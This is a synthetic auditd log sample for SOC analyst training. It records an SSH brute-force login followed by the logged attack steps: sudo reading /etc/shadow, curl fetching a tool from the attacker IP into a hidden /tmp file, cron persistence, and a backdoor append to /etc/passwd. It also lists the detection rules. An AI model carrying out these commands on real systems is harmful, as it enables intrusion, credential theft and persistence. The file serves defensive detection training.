@@ -1,0 +1,65 @@
+# SYNTHETIC auditd sample  -  SOC-200 Module 07  -  NOT a real capture.
+# Host: web01 (10.10.10.60), a public-facing Linux server. Adversary source: 203.0.113.37.
+# Shape matches /var/log/audit/audit.log. One logical EVENT = all records sharing the same
+# audit(<epoch>.<ms>:<serial>) id. Read with  ausearch -i  or  scripts/parse-audit.py.
+#
+# Epoch crib (all UTC, 2026-12-15):  1797328687 = 09:58:07   1797329112 = 10:05:12
+#                                    1797329122 = 10:05:22   1797329200 = 10:06:40
+#                                    1797329235 = 10:07:15   1797329282 = 10:08:02
+#                                    1797329331 = 10:08:51
+# Accounts:  deploy auid=1005   asmith auid=1001   root uid=0
+# Rules in force (see content.md Detection section):
+#   -a always,exit -F arch=b64 -S execve -k exec
+#   -w /etc/shadow  -p wra -k shadow-access
+#   -w /etc/passwd  -p wa  -k identity
+#   -w /etc/crontab -p wa  -k cron
+#   -w /var/spool/cron -p wa -k cron
+
+### [baseline] 09:58:07  nightly CI publickey login by deploy from the INTERNAL host 10.10.10.50
+type=USER_LOGIN msg=audit(1797328687.004:4401): pid=1180 uid=0 auid=1005 ses=42 msg='op=login id=1005 exe="/usr/sbin/sshd" hostname=10.10.10.50 addr=10.10.10.50 terminal=ssh res=success'
+type=CRED_ACQ msg=audit(1797328687.004:4402): pid=1180 uid=0 auid=1005 ses=42 msg='op=PAM:setcred acct="deploy" exe="/usr/sbin/sshd" hostname=10.10.10.50 addr=10.10.10.50 terminal=ssh res=success'
+
+### [baseline] 10:01:10  asmith runs apt update via sudo (normal admin maintenance)
+type=USER_CMD msg=audit(1797328870.221:4455): pid=1990 uid=1001 auid=1001 ses=39 msg='cwd="/home/asmith" cmd=6170742075706461746520 exe="/usr/bin/sudo" terminal=pts/1 res=success'
+
+### [1] 10:05:12  SSH password FAILURES, deploy + invalid users, from EXTERNAL 203.0.113.37
+type=USER_AUTH msg=audit(1797329112.880:4501): pid=2101 uid=0 auid=4294967295 ses=4294967295 msg='op=PAM:authentication acct="admin" exe="/usr/sbin/sshd" hostname=203.0.113.37 addr=203.0.113.37 terminal=ssh res=failed'
+type=USER_AUTH msg=audit(1797329114.310:4503): pid=2103 uid=0 auid=4294967295 ses=4294967295 msg='op=PAM:authentication acct="root" exe="/usr/sbin/sshd" hostname=203.0.113.37 addr=203.0.113.37 terminal=ssh res=failed'
+type=USER_AUTH msg=audit(1797329116.550:4505): pid=2105 uid=0 auid=4294967295 ses=4294967295 msg='op=PAM:authentication acct="deploy" exe="/usr/sbin/sshd" hostname=203.0.113.37 addr=203.0.113.37 terminal=ssh res=failed'
+type=USER_AUTH msg=audit(1797329118.770:4507): pid=2107 uid=0 auid=4294967295 ses=4294967295 msg='op=PAM:authentication acct="deploy" exe="/usr/sbin/sshd" hostname=203.0.113.37 addr=203.0.113.37 terminal=ssh res=failed'
+type=USER_AUTH msg=audit(1797329120.990:4509): pid=2109 uid=0 auid=4294967295 ses=4294967295 msg='op=PAM:authentication acct="deploy" exe="/usr/sbin/sshd" hostname=203.0.113.37 addr=203.0.113.37 terminal=ssh res=failed'
+
+### [2] 10:05:22  SSH password SUCCESS for deploy from 203.0.113.37  (the guess landed) -> session 57
+type=USER_AUTH msg=audit(1797329122.447:4515): pid=2140 uid=0 auid=4294967295 ses=4294967295 msg='op=PAM:authentication acct="deploy" exe="/usr/sbin/sshd" hostname=203.0.113.37 addr=203.0.113.37 terminal=ssh res=success'
+type=CRED_ACQ msg=audit(1797329122.448:4516): pid=2140 uid=0 auid=1005 ses=57 msg='op=PAM:setcred acct="deploy" exe="/usr/sbin/sshd" hostname=203.0.113.37 addr=203.0.113.37 terminal=ssh res=success'
+type=USER_LOGIN msg=audit(1797329122.450:4517): pid=2140 uid=0 auid=1005 ses=57 msg='op=login id=1005 exe="/usr/sbin/sshd" hostname=203.0.113.37 addr=203.0.113.37 terminal=/dev/pts/0 res=success'
+type=USER_START msg=audit(1797329122.455:4518): pid=2140 uid=0 auid=1005 ses=57 msg='op=PAM:session_open acct="deploy" exe="/usr/sbin/sshd" hostname=203.0.113.37 addr=203.0.113.37 terminal=ssh res=success'
+
+### [3] 10:06:40  deploy sudo's and reads /etc/shadow  (note auid=1005 but euid=0)
+type=USER_CMD msg=audit(1797329200.500:4522): pid=2208 uid=1005 auid=1005 ses=57 msg='cwd="/home/deploy" cmd=636174202F6574632F736861646F77 exe="/usr/bin/sudo" terminal=pts/0 res=success'
+type=SYSCALL msg=audit(1797329200.512:4523): arch=c000003e syscall=59 success=yes exit=0 ppid=2208 pid=2210 auid=1005 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 comm="cat" exe="/usr/bin/cat" subj=unconfined key="exec"
+type=EXECVE msg=audit(1797329200.512:4523): argc=2 a0="cat" a1="/etc/shadow"
+type=CWD msg=audit(1797329200.512:4523): cwd="/home/deploy"
+type=PATH msg=audit(1797329200.512:4523): item=0 name="/bin/cat" inode=262241 dev=fd:00 mode=0100755 ouid=0 ogid=0 nametype=NORMAL
+type=PROCTITLE msg=audit(1797329200.512:4523): proctitle=636174002F6574632F736861646F77
+type=SYSCALL msg=audit(1797329200.515:4524): arch=c000003e syscall=257 success=yes exit=3 ppid=2208 pid=2210 auid=1005 uid=0 euid=0 comm="cat" exe="/usr/bin/cat" subj=unconfined key="shadow-access"
+type=PATH msg=audit(1797329200.515:4524): item=0 name="/etc/shadow" inode=131079 dev=fd:00 mode=0100640 ouid=0 ogid=42 nametype=NORMAL
+
+### [4] 10:07:15  deploy downloads a tool with curl to a hidden path in /tmp
+type=SYSCALL msg=audit(1797329235.113:4531): arch=c000003e syscall=59 success=yes exit=0 ppid=2140 pid=2301 auid=1005 uid=1005 gid=1005 euid=1005 comm="curl" exe="/usr/bin/curl" subj=unconfined key="exec"
+type=EXECVE msg=audit(1797329235.113:4531): argc=5 a0="curl" a1="-s" a2="http://203.0.113.37/x/kthread" a3="-o" a4="/tmp/.kthreadd"
+type=CWD msg=audit(1797329235.113:4531): cwd="/home/deploy"
+type=PROCTITLE msg=audit(1797329235.113:4531): proctitle=6375726C002D730068747470...
+
+### [5] 10:08:02  deploy installs cron persistence by writing to /var/spool/cron/crontabs/deploy
+type=SYSCALL msg=audit(1797329282.661:4540): arch=c000003e syscall=59 success=yes exit=0 ppid=2140 pid=2355 auid=1005 uid=1005 euid=1005 comm="crontab" exe="/usr/bin/crontab" subj=unconfined key="exec"
+type=EXECVE msg=audit(1797329282.661:4540): argc=2 a0="crontab" a1="-e"
+type=PROCTITLE msg=audit(1797329282.661:4540): proctitle=63726F6E746162002D65
+type=SYSCALL msg=audit(1797329282.902:4541): arch=c000003e syscall=82 success=yes exit=0 ppid=2140 pid=2355 auid=1005 uid=1005 euid=1005 comm="crontab" exe="/usr/bin/crontab" subj=unconfined key="cron"
+type=PATH msg=audit(1797329282.902:4541): item=0 name="/var/spool/cron/crontabs/deploy" inode=131402 dev=fd:00 mode=0100600 ouid=1005 ogid=43 nametype=CREATE
+
+### [6] 10:08:51  deploy adds a backdoor account by appending to /etc/passwd  (identity watch fires)
+type=SYSCALL msg=audit(1797329331.044:4552): arch=c000003e syscall=257 success=yes exit=4 ppid=2208 pid=2402 auid=1005 uid=0 euid=0 comm="tee" exe="/usr/bin/tee" subj=unconfined key="identity"
+type=EXECVE msg=audit(1797329331.044:4552): argc=3 a0="tee" a1="-a" a2="/etc/passwd"
+type=PATH msg=audit(1797329331.044:4552): item=0 name="/etc/passwd" inode=131073 dev=fd:00 mode=0100644 ouid=0 ogid=0 nametype=NORMAL
+type=PROCTITLE msg=audit(1797329331.044:4552): proctitle=746565002D61002F6574632F706173737764
